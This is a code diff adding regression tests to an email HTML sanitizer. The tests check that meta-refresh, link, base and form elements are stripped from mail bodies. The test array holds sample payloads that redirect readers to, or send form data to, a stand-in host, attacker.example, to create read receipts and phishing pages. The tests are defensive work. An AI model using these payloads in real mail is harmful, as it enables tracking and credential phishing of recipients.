@@ -144,3 +144,38 @@ describe('sanitizeEmailHtml (Gitea #26, mutation XSS)', () => {
     }
   });
 });
+
+describe('navigation machinery in mail bodies (Gitea #119)', () => {
+  /**
+   * `<meta http-equiv="refresh">` placed after body content stays in `<body>`
+   * and IS honoured by browsers, so opening a mail navigated the sandboxed
+   * reader frame to the sender's URL immediately — a read receipt with no
+   * "Load images" consent, followed by a phishing page inside the reader
+   * chrome. `link`, `base` and `form` are the same class of mail-body
+   * machinery (remote stylesheet fetch, link rewriting, credential-shaped
+   * input), so the sanitizer drops all four before any attribute is read.
+   */
+  const payloads: readonly string[] = [
+    '<p>Hi</p><meta http-equiv="refresh" content="0; url=https://attacker.example/opened?mid=1">',
+    '<meta http-equiv="refresh" content="0; url=https://attacker.example/">',
+    '<p>x</p><link rel="stylesheet" href="https://attacker.example/x.css">',
+    '<base href="https://attacker.example/"><p>y</p>',
+    '<form action="https://attacker.example/collect"><input name="pk"></form>',
+  ];
+
+  it.each(payloads)('leaves no navigation element at the sink: %#', (payload) => {
+    const output = sanitizeEmailHtml(payload);
+    const reparsed = reparseAtSink(output);
+
+    expect(reparsed.querySelector('meta, link, base, form'), `element survived: ${output}`).toBeNull();
+    expect(output.toLowerCase()).not.toContain('http-equiv');
+    expect(output).not.toContain('attacker.example');
+  });
+
+  it('keeps the readable content around a dropped element', () => {
+    const reparsed = reparseAtSink(
+      sanitizeEmailHtml('<meta http-equiv="refresh" content="0; url=https://attacker.example/"><p>kept</p>'),
+    );
+    expect(reparsed.textContent).toContain('kept');
+  });
+});
